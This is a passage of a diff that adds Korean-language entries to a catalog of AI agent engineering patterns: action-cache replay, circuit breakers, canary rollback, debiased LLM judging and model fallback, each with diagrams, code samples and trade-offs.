+    subgraph "Subsequent Runs (Cache-Powered)"
+        H[User Request] --> I{Cache Exists?}
+        I -->|Yes| J[Load Action Cache]
+        J --> K[Replay Action 1]
+        K --> L{XPath Works?}
+        L -->|Yes| M[Replay Action 2]
+        L -->|No| N[LLM Fallback]
+        N --> M
+        M --> O{XPath Works?}
+        O -->|Yes| P[Complete - Zero LLM Cost]
+        O -->|No| Q[LLM Fallback]
+        Q --> P
+    end
+    style B fill:#f9f,stroke:#333
+    style P fill:#9f9,stroke:#333
+```
+
+```typescript
+const agent = new HyperAgent(browser);
+const cache = await agent.executeTask("Login and navigate to dashboard", {
+  enableActionCache: true,
+});
+```
+
+```typescript
+fs.writeFileSync('workflows/login-cache.json', JSON.stringify(cache, null, 2));
+
+const savedCache = JSON.parse(fs.readFileSync('workflows/login-cache.json', 'utf-8'));
+const result = await page.runFromActionCache(savedCache, {
+  maxXPathRetries: 3,
+  fallbackToLLM: true,
+});
+```
+
+```typescript
+it('should login successfully', async () => {
+  const cache = JSON.parse(readFileSync('workflows/login-cache.json'));
+  const result = await page.runFromActionCache(cache);
+
+  expect(result.finalState.success).toBe(true);
+});
+```
+
+### Problem
+
+LLM 기반 agent 실행은 비용과 지연 면에서 비싸고 비결정적임. 같은 workflow를 여러 번 실행하면 결과가 달라지고 LLM 비용이 반복해서 듦. 동일한 작업에도 매번 token을 소모하고, 같은 입력이 다른 출력을 냄. 그래서 regression test, 빠른 반복 테스트, CI/CD 통합이 사실상 어려움.
+
+### Solution
+
+실행 중 모든 action을 XPath, frame index, 실행 세부 정보 같은 정확한 metadata와 함께 기록해, LLM 호출 없이 결정적으로 재생할 수 있게 함. cache는 page 구조가 조금 바뀌어도 재생할 수 있을 만큼 정보를 담음. 이 패턴은 강화학습의 experience replay를 바탕으로 함. 첫 실행은 LLM이 수행하며 stepIndex, instruction, elementId, method, arguments, frameIndex, xpath, actionType, success, message를 담은 ActionCacheEntry를 만듦. 재생 시 1) cache의 XPath를 바로 시도하고, 2) 실패하면 normalize한 XPath 변형으로 재시도(maxXPathRetries: 3)하고, 3) 그래도 실패하면 LLM으로 요소를 찾고, 4) 성공한 결과로 cache를 갱신함. cache에서 standalone script를 생성해 수동 디버깅이나 CI에도 씀.
+
+### When to use
+
+- 같은 browser workflow를 여러 번 실행할 때
+- 실행당 LLM 비용이나 지연이 너무 클 때
+- CI에서 agent workflow의 결정적 regression test가 필요할 때
+
+### Avoid when
+
+- workflow가 결정적이지 않고 실행마다 바뀔 때
+- 대상 UI가 큰 redesign을 자주 겪을 때
+
+### Trade-offs: Pros
+
+- cache된 XPath가 유효하면 재생 시 LLM 비용이 거의 0이 됨. 가장 가까운 측정 사례인 agent serving의 plan caching은 평균 50.31% 비용 절감을 보고함(arXiv:2506.14852)
+- 결정적 regression test로 수정이 기존 workflow를 깨지 않는지 확인함
+- 재생은 LLM 추론을 건너뛰어 model 지연이 아닌 browser 자동화 속도로 실행됨
+- cache가 전체 실행 기록을 제공해 디버깅에 도움이 됨
+- workflow를 standalone 자동화 script로 내보낼 수 있음
+- LLM fallback으로 page 구조 변경에 유연하게 대응함
+
+### Trade-offs: Cons
+
+- cache를 저장, 버전 관리, 무효화하는 관리 부담이 있음
+- 큰 UI redesign에는 XPath가 깨짐
+- 첫 실행에는 여전히 전체 LLM 실행 비용이 듦
+- cache가 쌓여 정리가 필요한 저장 복잡성이 있음
+- 결정적 workflow에서만 동작해 범용적이지 않음
+
+---
+
+## Adaptive Sandbox Fan-Out Controller
+
+`adaptive-sandbox-fanout-controller` · [View Original →](https://agentic-patterns.com/patterns/adaptive-sandbox-fanout-controller/)
+
+> 작은 batch의 병렬 sandbox로 시작한 뒤, 초기 성공, 분산, 오류 신호에 따라 규모를 늘리거나, 일찍 멈추거나, prompt를 다듬음.
+
+### Diagrams & Code
+
+```mermaid
+flowchart TD
+    A[Task] --> B[Launch small batch N=3-5]
+    B --> C[Collect early results]
+    C --> D{Signals}
+    D -->|Good success + high variance| E[Increase N]
+    D -->|Good success + high confidence| F[Stop early + return winner]
+    D -->|Clustered failures| G[Prompt/spec refinement step]
+    D -->|Ambiguous / large task| H[Decompose + sub-agent investigation]
+    E --> C
+    G --> B
+    H --> B
+```
+
+### Problem
+
+병렬 sandbox는 10, 100, 1000개 실행을 쉽게 띄울 수 있지만 곧 문제가 생김. 어떤 N 이후로는 중복 실패나 거의 같은 해법에 비용을 쓰는 수확 체감이 생기고, prompt가 불충분하면 N을 늘려도 오류만 늘어남. 무제한 fan-out은 예산, rate limit, queue를 압도할 수 있고, 잘못 조정한 임계값은 scale-up과 scale-down 사이의 진동을 일으킴. 'N=10 고정' 같은 정적 정책은 작업 난이도, model 분산, 관측된 실패율에 적응하지 못하고, 대부분 구현은 실제 신호 기반 적응 대신 정적 상한을 씀.
+
+### Solution
+
+초기 실행에서 관측한 신호로 fan-out을 실시간으로 조정하는 controller를 추가함. 이는 Recursive Best-of-N Delegation(수준별 N 고정)이나 Inference-Time Scaling(질의당 계산 증가)과 달리 N을 런타임에 정하는 controller임. 핵심 루프: 1) N=3-5 같은 작은 batch로 시작함. 2) 처음 X개 실행이 끝나거나 T초 후 성공률, 다양성 점수, judge confidence와 승자 차이, 오류 군집도를 계산함. 3) 성공률은 좋지만 품질 분산이 크면 규모를 늘리고, judge가 확신하고 test가 통과하며 해법이 수렴하면 일찍 멈추고, 모두 같은 방식으로 실패하면 prompt나 spec을 다듬고, 반복 실패가 분해 필요를 시사하면 조사용 sub-agent로 전략을 바꿈. 4) 최대 sandbox 수, 최대 실행 시간, 'no-progress' 중단 조건으로 예산을 제한함. 5) scale-up과 중단에 다른 임계값(예: confidence < 0.65면 확장, > 0.75일 때만 중단)을 써서 hysteresis로 진동을 막음.
+
+### When to use
+
+- 병렬 sandbox에서 best-of-N code 생성을 실행할 때
+- unit test 같은 저렴한 객관적 검사가 있을 때
+- 고정 N이 비용과 지연을 낭비할 때
+
+### Avoid when
+
+- 결과에 대한 객관적 검사나 신뢰할 수 있는 scoring 함수가 없을 때
+- 작업당 한 번 실행으로 충분할 때
+
+### Trade-offs: Pros
+
+- prompt가 나쁠 때 오류가 규모만큼 커지는 것을 막음
+- 확실한 승자가 나오면 일찍 멈춰 비용을 줄임
+- 예산과 no-progress 중단으로 sandbox swarm을 production에서 안전하게 씀
+
+### Trade-offs: Cons
+
+- 실패 signature, confidence, 다양성 수집을 위한 계측이 필요함
+- 진동(scale up/down thrash)을 피하려면 신중한 기본값과 hysteresis가 필요함
+- 나쁜 scoring 함수는 너무 이른 중단을 일으킬 수 있음
+- 검증된 구현이 적고, 대부분 시스템은 실제 신호 기반 적응 대신 정적 상한을 씀
+
+---
+
+## Agent Circuit Breaker
+
+`agent-circuit-breaker` · [View Original →](https://agentic-patterns.com/patterns/agent-circuit-breaker/)
+
+> tool별 실패율을 추적하고 고장 난 tool endpoint를 일시적으로 차단해, agent가 반복 실패하는 tool에 토큰과 시간을 낭비하지 않게 함.
+
+### Diagrams & Code
+
+```mermaid
+stateDiagram-v2
+    [*] --> Closed
+    Closed --> Open: failure_count >= threshold
+    Open --> HalfOpen: cooldown_elapsed
+    HalfOpen --> Closed: probe_succeeds
+    HalfOpen --> Open: probe_fails
+```
+
+```python
+class AgentCircuitBreaker:
+    def __init__(self, failure_threshold=3, cooldown_seconds=60):
+        self.state = "closed"
+        self.failure_count = 0
+        self.threshold = failure_threshold
+        self.cooldown = cooldown_seconds
+        self.opened_at = None
+
+    def call(self, tool_fn, *args, **kwargs):
+        if self.state == "open":
+            if time.time() - self.opened_at >= self.cooldown:
+                self.state = "half_open"  # Allow one probe
+            else:
+                raise CircuitOpenError(f"Circuit open — tool disabled for {self.cooldown}s")
+
+        try:
+            result = tool_fn(*args, **kwargs)
+            if self.state == "half_open":
+                self.state = "closed"
+                self.failure_count = 0
+            return result
+        except Exception as e:
+            self.failure_count += 1
+            if self.failure_count >= self.threshold:
+                self.state = "open"
+                self.opened_at = time.time()
+            raise
+```
+
+```python
+# In your agent's tool execution layer
+breakers = {
+    "web_search": AgentCircuitBreaker(failure_threshold=3, cooldown_seconds=60),
+    "code_exec": AgentCircuitBreaker(failure_threshold=2, cooldown_seconds=120),
+    "database":  AgentCircuitBreaker(failure_threshold=3, cooldown_seconds=30),
+}
+
+def execute_tool(tool_name, *args):
+    breaker = breakers.get(tool_name)
+    if breaker:
+        return breaker.call(tools[tool_name], *args)
+    return tools[tool_name](*args)
+```
+
+### Problem
+
+외부 tool(API, 데이터베이스, 웹 스크레이퍼, 코드 실행기)을 쓰는 agent는 endpoint가 저하되거나 사용 불가가 되어도 계속 호출하며, 성공하지 않을 재시도에 토큰을 소모함. 그 결과 토큰 낭비, 지연 증폭, 연쇄 실패(하나의 tool이 죽으면 agent 전체가 멈춤)가 생김. model 수준 failover와 달리, tool 수준 실패에서는 agent가 세션 중에 특정 tool이 고장 났음을 알고 사용을 멈춰야 함.
+
+### Solution
+
+분산 시스템의 고전적인 Circuit Breaker 패턴을 agent tool 호출에 적용함. breaker가 각 tool 호출을 감싸고 실패율을 추적하며 세 상태를 오감: Closed(정상 통과, 실패 횟수 집계), Open(실제 호출 없이 즉시 차단하고 캐시된 오류나 fallback 반환), Half-Open(probe 호출 1회 허용, 성공 시 Closed, 실패 시 Open). agent 특화 요소로 N회 실패뿐 아니라 N 토큰 낭비 기준의 token-aware threshold를 둠. circuit이 열리면 system prompt에 알려 대체 tool을 고르게 하고(fallback routing), tool마다 별도 breaker를 둠. 상태는 세션 단위로 agent 세션 사이에 초기화함.
+
+### When to use
+
+- agent가 실패할 수 있는 외부 API나 tool을 호출함
+- 재시도가 진전 없이 토큰을 소모함
+- fallback용 tool provider가 여러 개 있음
+
+### Avoid when
+
+- 모든 tool이 로컬이고 결정적임
+- 재시도 로직이 없는 single-shot agent
+
+### Trade-offs: Pros
+
+- 고장 난 tool에 대한 헛된 재시도로 인한 토큰 낭비를 막음
+- graceful degradation 가능: 사용 가능한 tool로 계속 작업함
+- 자가 복구: half-open probe가 회복된 tool을 자동으로 복원함
+- 구현이 간단함(핵심 로직 약 50줄)
+- 세션 단위 상태라 영속 breaker의 상태 관리 복잡성을 피함
+
+### Trade-offs: Cons
+
+- tool 호출 주변에 간접 계층이 추가됨
+- threshold 조정에 각 tool의 실패 특성 이해가 필요함
+- 재시도 1회로 자연 해결될 간헐적 오류를 가릴 수 있음
+- agent가 CircuitOpenError를 적절히 처리하도록 prompt해야 함(fallback 인지)
+- 신뢰도 높은 tool이 1~2개뿐인 agent에는 쓸모가 적음
+
+---
+
+## Canary Rollout and Automatic Rollback for Agent Policy Changes
+
+`canary-rollout-and-automatic-rollback-for-agent-policy-changes` · [View Original →](https://agentic-patterns.com/patterns/canary-rollout-and-automatic-rollback-for-agent-policy-changes/)
+
+> agent policy 변경을 먼저 작은 트래픽 일부에 배포하고, guardrail 지표를 모니터링하며, 마지막 안정 버전으로 자동 rollback함.
+
+### Diagrams & Code
+
+```javascript
+policy = registry.current_candidate()
+traffic = splitter.assign(request, canary_percent=5)
+
+response = run_agent(policy if traffic.canary else registry.stable())
+metrics.ingest(response, policy.version)
+
+if monitors.breach(policy.version):
+    registry.rollback_to_stable()
+    alert("auto rollback executed", policy.version)
+```
+
+### Problem
+
+agent 동작은 prompt 업데이트, tool policy, routing 규칙, evaluator threshold를 통해 자주 바뀜. 작은 policy 수정도 비용, 지연, 안전, 작업 품질에 넓은 회귀를 만들 수 있음. 단계적 노출 없는 전체 배포는 rollback을 느리게 하고 사용자 영향을 키움.
+
+### Solution
+
+agent policy 변경을 production 릴리스처럼 다룸: 작은 트래픽 일부에 먼저 배포하고, 선행 지표를 모니터링하며, guardrail 위반 시 자동 rollback함. 핵심 구성 요소는 고정 비율을 새 policy로 보내는 traffic splitter, 불변 식별자를 가진 policy version registry, 품질·지연·실패율·안전 flag·지출·목표 달성률·무한 루프 감지를 위한 실시간 monitor, 수동 개입 없이 이전 안정 policy를 복원하는 rollback 자동화임. 선택적으로 shadow mode로 사용자 노출 전에 기술적 안정성을 검증함. 예시 단계(출처가 규정한 값은 아니므로 트래픽과 위험에 맞게 조정): 1% canary, 5-10% 검증 단계(더 엄격한 threshold), 25-50% soak 기간, 모든 SLO와 안전 조건이 유지될 때만 100% 배포. rollback trigger는 배포 전에 정의하고, 오탐을 피하기 위해 관찰 window(예: 2분 이상)를 두며, 항상 마지막 known-good 버전으로 결정적으로 복원함.
+
+### When to use
+
+- prompt, tool policy, routing 규칙이 자주 바뀜
+- 작은 policy 수정이 비용, 지연, 안전, 품질의 회귀를 일으킬 수 있음
+
+### Avoid when
+
+- 회귀를 감지할 실시간 telemetry가 없음
+- policy가 버전 관리되지 않아 rollback으로 known-good 상태를 복원할 수 없음
+
+### Trade-offs: Pros
+
+- 영향 범위(blast radius)를 제한함
+- 복구 시간을 줄임
+
+### Trade-offs: Cons
+
+- 릴리스 orchestration이 필요함
+- 더 풍부한 telemetry가 필요함
+- 명확한 버전 관리 습관이 필요함
+
+---
+
+## Dead-Man's Switch for Scheduled Agent Jobs
+
+`dead-mans-switch-for-scheduled-agent-jobs` · [View Original →](https://agentic-patterns.com/patterns/dead-mans-switch-for-scheduled-agent-jobs/)
+
+> 각 scheduled job이 로그에 성공 sentinel을 쓰고, 별도 checker가 sentinel이 없거나 오래되면 task를 등록함.
+
+### Diagrams & Code
+
+```javascript
+for task in tracked_tasks:
+    log = latest_log(task)
+    if task.manual and log is None:        status = MANUAL_OK
+    elif log is None or age(log) > task.window: status = STALE
+    elif task.sentinel not in log.text:    status = NO_SENTINEL
+    else:                                  status = FRESH
+    if status not in (FRESH, MANUAL_OK):
+        file_finding(task, status)   # lands in the agent's task queue
+```
+
+### Problem
+
+agent workspace에는 아침 digest, 백그라운드 task manager, 주간 self-audit, 메모리 통합 같은 scheduled job이 쌓임. 이 job들은 조용히 실패함. scheduler 설정 오류, 만료된 OAuth 토큰, 권한 회귀는 사람이 보는 곳에 오류를 내지 않고 로그가 그냥 사라짐. 부재를 감시하는 것이 없어 고장 난 일일 job이 몇 주 동안 방치될 수 있음.
+
+### Solution
+
+모니터링 방향을 뒤집어, 오류가 아니라 성공의 부재에 알림을 냄. 모든 scheduled job은 마지막 동작으로 실행별 로그에 명시적 성공 sentinel(예: MORNING_BRIEF_OK)을 씀. freshness checker는 각 task의 주기와 staleness window를 알고 task별 최신 로그를 검사함: sentinel이 있고 최근이면 FRESH, 없거나 오래되면 finding을 등록함. finding은 별도 dashboard가 아니라 운영자가 이미 읽는 agent 자체 task queue에 들어감. task별 manual flag로 on-demand job을 staleness 검사에서 제외해 오경보를 막음. checker는 감시 대상과 다른 주기(주간 audit와 on-demand)로 실행되어, 새 인프라 없이 감시자를 누가 감시하느냐 문제를 해결함.
+
+### When to use
+
+- 2개 이상의 scheduled agent job이 무인으로 실행됨
+- 만료된 토큰, scheduler 오류, 권한 변경으로 job이 조용히 실패할 수 있음
+- 실행별 영속 로그가 있음
+
+### Avoid when
+
+- job이 실행은 되지만 잘못된 출력을 냄(sentinel로 감지 불가)
+- 정기 주기가 없는 on-demand job만 있음
+
+### Trade-offs: Pros
+
+- 설정 검사로는 못 잡는 실패 유형을 잡음('설정됨'은 '실행 중'이 아님)
+- 외부 서비스가 필요 없음
+- sentinel 규칙은 job당 한 줄의 비용만 듦
+
+### Trade-offs: Cons
+
+- job이 추가·삭제될 때마다 task별 설정을 최신으로 유지해야 함
+- 실행은 되지만 쓰레기 출력을 내는 job도 sentinel을 통과함
+- checker 자체에도 실행할 host 주기가 필요함
+
+---
+
+## Debiased LLM-as-a-Judge Evaluation
+
+`debiased-llm-as-a-judge-evaluation` · [View Original →](https://agentic-patterns.com/patterns/debiased-llm-as-a-judge-evaluation/)
+
+> 모델 judge의 점수가 release를 결정하기 전에 체계적 왜곡을 제거하는 패턴. 각 pairwise 비교의 순서를 바꾸고, 근거를 인용하는 좁은 pass/fail rubric 항목으로 채점하고, reference answer와 다른 model family의 judge를 제공하고, 먼저 사람 label과의 일치도를 측정함.
+
+### Diagrams & Code
+
+```mermaid
+flowchart TB
+    candA["Candidate A"] --> j1["Judge call with A first"]
+    candB["Candidate B"] --> j1
+    candA --> j2["Judge call with B first"]
+    candB --> j2
+    rub["Rubric items: one pass or fail question each, with an evidence quote"] --> j1
+    rub --> j2
+    ref["Reference answer for factual and reasoning items"] --> j1
+    ref --> j2
+    j1 --> sw{"Same winner in both orders?"}
+    j2 --> sw
+    sw -->|"yes"| win["Counted verdict"]
+    sw -->|"no"| tie["Tie, or escalate to a stronger judge or a person"]
+    code["Code grader: schema, arithmetic, exact strings, tool arguments"] --> rep["Report per rubric item"]
+    win --> rep
+    tie --> rep
+    cal["Human-labeled slice: agreement per item, bias probes"] -.->|"below target: repair the judge before it gates"| rub
+    rep -.->|"compared with"| cal
+```
+
+```javascript
+def score(candidate):                            # one output: one pass/fail verdict per rubric item
+    verdict = {}
+    for item in RUBRIC:
+        if item.kind == "code":                  # schema, arithmetic, tool arguments
+            verdict[item] = item.check(candidate)   # deterministic: no judge call
+        else:
+            verdict[item] = judge(item.ask, candidate, reference=item.reference)
+            require verdict[item].quote in candidate.text  # no evidence quote, no verdict
+    return verdict
+
+def compare(a, b, reference=None):               # pairwise: the judge sees both orders
+    ab, ba = judge_pair(a, b, reference), judge_pair(b, a, reference)  # A, B, or TIE
+    if ab == ba and ab != TIE: return ab         # the same winner in both orders: count it
+    return TIE                                   # else a tie, or escalate to a person
+
+def calibrate(judge_version, labeled):           # people gave a verdict for each item
+    for item in judge_items(RUBRIC):
+        tp, fp, fn = confusion(judge_version, labeled, item)
+        require precision(tp, fp) >= item.min_precision
+        require recall(tp, fn) >= item.min_recall
+    for probe in bias_probes(labeled):           # swapped order, padded copy, same-family pair
+        require judge_version(probe.input) == probe.expected
+```
+
+### Problem
+
+모델 judge(LLM-as-a-judge)는 정답이 없는 출력의 일반적 채점기이지만, 전체 점수나 둘 중 더 나은 쪽을 묻는 일반 prompt는 체계적 오류를 만들고 release gate가 그 오류를 그대로 물려받음. Zheng et al.은 MT-bench에서 position bias(GPT-4는 순서를 바꿔도 같은 판정이 65.0%, GPT-3.5 46.2%, Claude-v1 23.8%), verbosity bias(정보 없이 늘린 답을 GPT-3.5와 Claude-v1이 91.3%, GPT-4가 8.7% 선호), self-enhancement bias(GPT-4가 자신의 승률을 사람보다 10% 높게 줌)를 측정함. 또한 judge는 사실과 산술에서 틀릴 수 있으며, GPT-4는 수학 판정 20건 중 14건에서 틀린 답을 맞다고 판정함. 그 결과 순서 의존, 길이 보상, 다른 family의 regression 은폐, 어떤 요구 사항이 실패했는지 모르는 문제가 생김.
+
+### Solution
+
+의미 판단이 필요한 항목에만 모델 judge를 유지하고, 네 가지 통제로 왜곡을 제거한 뒤 gate 전에 calibrate함. 1) 순서 교환: 각 쌍을 (A, B)와 (B, A)로 채점하고 두 순서에서 같은 후보가 이길 때만 승리로 세며, 판정이 다르면 tie 처리하거나 더 강한 judge나 사람에게 넘김. 2) pass/fail rubric 항목 분해: '1–10점' 대신 관찰 가능한 요구 사항 하나를 묻는 좁은 항목을 쓰고, 판정 전에 근거 인용을 요구하며 인용 없는 판정은 거부함. schema, 산술, 정확한 문자열, tool-call 인자는 코드로 채점함. 3) 사실·추론 항목에 golden answer 같은 reference를 prompt에 넣고, 다른 model family의 judge 하나 또는 두 family의 judge 둘을 써서 일치할 때만 pass로 셈. 4) 사람이 사례 일부를 항목별로 label하고, 항목별 일치도(precision/recall 또는 Cohen's kappa), position bias, verbosity bias, family 선호를 측정하며, judge 모델·prompt·rubric이 바뀌면 다시 calibrate함.
+
+### When to use
+
+- 모델이 두 출력을 비교하거나 한 출력을 기준에 맞춰 채점할 때
+- judge 점수가 release를 결정하거나, regression을 표시하거나, reward model을 학습시킬 때
+- 후보들의 길이나 완성도가 다르거나, 후보가 judge와 같은 family에서 나올 때
+- 테스트 대상 시스템은 그대로인데 judge 모델이나 prompt를 바꾼 뒤 점수가 바뀌었을 때
+
+### Avoid when
+
+- 요구 사항이 결정적일 때(schema, 산술, 정확한 문자열): 코드로 채점
+- rubric도 label된 예시도 없는 취향 판단일 때
+- judge를 테스트하기 위해 사례 일부를 label할 사람이 없을 때
+
+### Trade-offs: Pros
+
+- 판정이 후보의 순서, 길이, family에 의존하지 않음
+- 각 판정이 근거를 담아, 실패한 항목이 무엇을 고칠지 보여 줌
+- calibration 수치가 judge가 어떤 종류의 사례에서 신뢰할 만한지 보여 줌
+- 코드가 각 invariant를 더 빠르게, 오류 없이 채점함
+
+### Trade-offs: Cons
+
+- 비교마다 judge 호출 2번, 판정마다 근거 token이 필요함
+- label된 일부 사례에 사람 시간이 들고, judge가 바뀔 때마다 새로 해야 함
+- 일관된 승리만 세므로 tie 비율이 늘어남
+- 좁은 항목은 rubric에 없는 품질을 놓칠 수 있음
+
+---
+
+## Evidence-Layered Evaluation for Interactive Agents
+
+`evidence-layered-evaluation-for-interactive-agents` · [View Original →](https://agentic-patterns.com/patterns/evidence-layered-evaluation-for-interactive-agents/)
+
+> interactive agent 실행을 task outcome assertion으로 채점하고, 각 결과를 actions, screenshots, replays, network, messages의 계층형 증거와 연결함
+
+### Diagrams & Code
+
+```text
+task + policy -> isolated run -> action/visual/network/message capture
+                              |
+                              v
+                         outcome verifier
+                              |
+                     score + evidence bundle
+```
+
+### Problem
+
+interactive agent는 잘못된 plan, 잘못된 click, 일시적인 site 응답, 관련 상태를 관찰하지 못하는 evaluator 등 여러 이유로 잘못된 결과에 도달할 수 있음. 단일 success/failure 점수는 이런 원인을 숨기고 regression 재현을 어렵게 만듦. 특히 live website나 desktop application에서 task를 실행할 때 더 어려움.
+
+### Solution
+
+task outcome을 주요 판단 신호로 유지하면서 평가 증거를 계층별로 수집함. 실행마다 (1) final-state 또는 request-level assertion, (2) 순서대로 기록한 actions, (3) screenshots 등 시각 상태, (4) timing이 중요할 때 session replay, (5) browser 상태만으로 부족할 때 network requests, (6) 각 action으로 이어진 agent messages를 기록함. verifier는 결과를 보고하고, 그 결과를 설명하는 가장 작은 증거 계층과 연결함. 계층은 timestamp를 붙이고 run ID로 서로 연관시킴. 민감한 task에서는 collector를 끌 수 있으나, evaluator는 누락된 증거를 조용히 성공으로 처리하지 말고 어떤 계층을 사용할 수 있었는지 명시함.
+
+### When to use
+
+- browser 또는 desktop agent가 단일 pass/fail 점수로는 드러나지 않는 원인으로 실패하는 경우
+- live site나 app에서 regression 재현이 어려운 경우
+- 사람이 모호한 결과를 판정해야 하는 경우
+
+### Avoid when
+
+- 하나의 assertion으로 완전히 검증되는 결정적 출력의 task
+- storage 및 instrumentation overhead를 허용할 수 없는 경우
+- network 및 message log가 보관할 수 없는 민감 데이터를 담게 되는 경우
+
+### Trade-offs: Pros
+
+- 더 실행 가능한 실패 분석
+- 더 쉬운 regression 분류
+- 자동 검증과 사람 검토를 모두 지원
+- live task 성능 주장을 감사 가능하게 만듦
+
+### Trade-offs: Cons
+
+- 계층마다 storage 및 instrumentation overhead 증가
+- network 및 message log에 민감 데이터가 포함될 수 있음
+- clock drift와 불완전한 수집이 연관 분석을 복잡하게 만들 수 있음
+- 더 풍부한 증거가 evaluator의 정확성을 보장하지 않음
+
+---
+
+## Failover-Aware Model Fallback
+
+`failover-aware-model-fallback` · [View Original →](https://agentic-patterns.com/patterns/failover-aware-model-fallback/)
+
+> 모델 실패를 원인별로 분류하고, 재시도 가능한 오류일 때만 모델 체인을 따라 fallback함. auth, billing 오류와 사용자 중단에는 즉시 실패함.
+
+### Diagrams & Code
+
+```typescript
+type FailoverReason =
+  | "timeout"
+  | "rate_limit"
+  | "auth"
+  | "billing"
+  | "format"
+  | "context_overflow";
+
+type ModelCandidate = {
+  provider: string;
+  model: string;
+};
+
+async function runWithModelFallback<T>(params: {
+  candidates: ModelCandidate[];
+  run: (provider: string, model: string) => Promise<T>;
+}): Promise<{ result: T; provider: string; model: string; attempts: Attempt[] }> {
+  const attempts: Attempt[] = [];
+
+  for (const candidate of params.candidates) {
+    try {
+      const result = await params.run(candidate.provider, candidate.model);
+      return { result, provider: candidate.provider, model: candidate.model, attempts };
+    } catch (err) {
+      const reason = classifyFailoverReason(err);
+      if (reason === "auth" || reason === "billing") {
+        throw err;  // Retry won't help
+      }
+      if (isUserAbort(err)) {
+        throw err;  // User canceled; don't fallback
+      }
+      attempts.push({ provider: candidate.provider, model: candidate.model, error: err, reason });
+      // Continue to next candidate
+    }
+  }
+
+  throw new Error(`All models failed: ${attempts.map(a => a.error).join(" | ")}`);
+}
+
+function classifyFailoverReason(err: unknown): FailoverReason | null {
+  const status = getStatusCode(err);
+  if (status === 402) return "billing";
+  if (status === 429) return "rate_limit";
+  if (status === 401 || status === 403) return "auth";
+  if (status === 408) return "timeout";
+
+  const message = getErrorMessage(err).toLowerCase();
+  if (message.includes("timeout") || message.includes("timed out")) return "timeout";
+  if (message.includes("rate limit") || message.includes("too many requests")) return "rate_limit";
+  if (message.includes("context window") || message.includes("context length")) return "context_overflow";
+
+  return null;
+}
+```
+
+```typescript
+function isUserAbort(err: unknown): boolean {
+  // Only treat explicit AbortError names as user aborts
+  // Message-based checks (e.g., "aborted") can mask timeouts
+  if (!err || typeof err !== "object") return false;
+  const name = "name" in err ? String(err.name) : "";
+  return name === "AbortError" && !isTimeoutError(err);
+}
+```
+
+```yaml
+agents:
+  defaults:
+    model:
+      primary: "anthropic/claude-sonnet-4-20250514"
+      fallbacks:
+        - "openai/gpt-4o"
+        - "google/gemini-2.0-flash"
+```
+
+### Problem
+
+AI 모델 요청은 다양하고 불투명한 이유로 실패함. 단순 재시도 로직은 backoff 재시도가 유효한 일시적 실패(timeout, rate limit), 재시도가 소용없는 의미적 실패(auth, billing), 재시도가 자원을 낭비하고 사용자를 불편하게 하는 사용자 중단을 구분하지 못함. 여러 모델이나 provider를 쓰는 에이전트는 실패 의미를 존중하고 재시도 루프를 피하며 명확한 진단을 주는 fallback 전략이 필요함.
+
+### Solution
+
+의미 기반 오류 분류와 fallback 체인을 결합함. 각 실패를 timeout, rate_limit, auth, billing, format, context_overflow 같은 reason 타입으로 분류하고, provider별 오류 코드를 공통 타입으로 매핑함. timeout과 rate_limit은 체인의 다음 모델로 재시도하고, auth와 billing은 즉시 실패하며, format과 context_overflow는 요청을 조정해 재시도할 수 있음. 사용자 중단(AbortError)은 timeout에 의한 중단과 구분해 즉시 rethrow함. 요청마다 순서 있는 {provider, model} 후보 체인을 설정하고, provider별 allowlist와 cooldown 추적으로 호환되지 않는 모델로의 fallback을 막음. 실패한 각 시도는 오류, reason, status code, provider/model과 함께 기록해 디버깅에 씀.
+
+### When to use
+
+- 에이전트가 여러 provider나 여러 모델을 호출함
+- timeout과 rate limit이 요청을 중단시킴
+- 무작정 재시도하면 auth나 billing 오류에 호출을 낭비함
+
+### Avoid when
+
+- 대체 provider가 없는 단일 모델
+- 하위 파싱이 모델 간 출력 차이를 처리하지 못함
+- 실패한 시도로 생기는 추가 지연과 API 비용을 받아들일 수 없음
+
+### Trade-offs: Pros
+
+- 복원력: 일시적 실패(timeout, rate limit)가 에이전트를 막지 않음
+- 비용 최적화: 프리미엄 모델을 쓸 수 없을 때 더 싼 모델로 fallback함
+- 명확한 진단: 시도 기록으로 어떤 모델이 왜 실패했는지 보임
+- 사용자 중단 존중: 사용자 취소와 timeout을 구분해 불필요한 fallback을 피함
+
+### Trade-offs: Cons
+
+- 지연 증가: 실패한 시도마다 성공 전 왕복 시간이 늘어남
+- 출력 불일치: 모델마다 응답이 달라 하위 파싱에 영향을 줌
+- 비용 누적: 논리적 요청 하나에 여러 API 비용이 생길 수 있음
+- 복잡한 설정: allowlist, 체인, provider별 동작 관리가 운영 부담을 늘림
+
+---
+
+## Fleet Cost Simulation Before Dispatch
+
+`fleet-cost-simulation-before-dispatch` · [View Original →](https://agentic-patterns.com/patterns/fleet-cost-simulation-before-dispatch/)
+
+> 실제 비용을 쓰기 전에 에이전트 fleet의 예산, 우선순위, 실패 복구 정책을 결정적 시나리오로 재생함. 그래서 starvation과 예산 소진 판정을 프로덕션이 아니라 CI에서 받음.
+
+### Diagrams & Code
+
+```javascript
+for scenario in [baseline, stress, starvation, deadline, token_bucket]:
+    result = simulate(fleet_policy, scenario, seed=fixed)
+    report = evaluate(result)   # per-agent dispatch/complete/degrade/reject,
+                                # per-resource consumed/remaining/utilization
+    if report.verdict == FAIL:   # e.g. Status: STARVED, background tier got 0 dispatches
+        tune(fleet_policy, budget)   # before production, not after
+```
+
+### Problem
+
+에이전트 fleet은 tokens, API calls, dollars라는 세 가지 부족한 자원을 쓰지만, 작업 비용은 실행 후에만 알 수 있음. 작업 도중 예산이 소진되면 돈을 이미 쓴 뒤에 작업 절반이 중단됨. strict_priority 정책은 부하 상황에서 background 에이전트를 무기한 굶길 수 있음. retry/abort/degrade/fallback 규칙은 실제 자원 상한에서 거의 테스트하지 않아서, 첫 quota 장애가 첫 테스트가 됨.
+
+### Solution
+
+fleet 정책과 프로덕션 사이에 결정적 시뮬레이터를 둠. 자원 예산, 에이전트 tier, 공정성 정책, 실패 복구 동작을 모델링함. baseline, stress, starvation, deadline, token-bucket 시나리오를 재생하고, 실제 작업을 보내기 전에 판정을 읽음. tokens, api_calls, dollars를 따로 추적하고, critical부터 best_effort까지의 tier와 fifo, strict_priority, weighted_fair, deadline_aware 정책을 조합해 effective priority를 계산함. 고정 seed로 실패를 재현해 수정을 증명함. 판정이 FAIL이면 프로덕션 전에 정책과 예산을 조정함.
+
+### When to use
+
+- 에이전트 fleet이 느리게 갱신되거나 갱신되지 않는 공유 자원 예산(tokens, API calls, dollars)을 씀
+- 우선순위와 공정성 정책이 코드 리뷰에서는 맞아 보이지만 부하가 걸리면 낮은 tier를 굶김
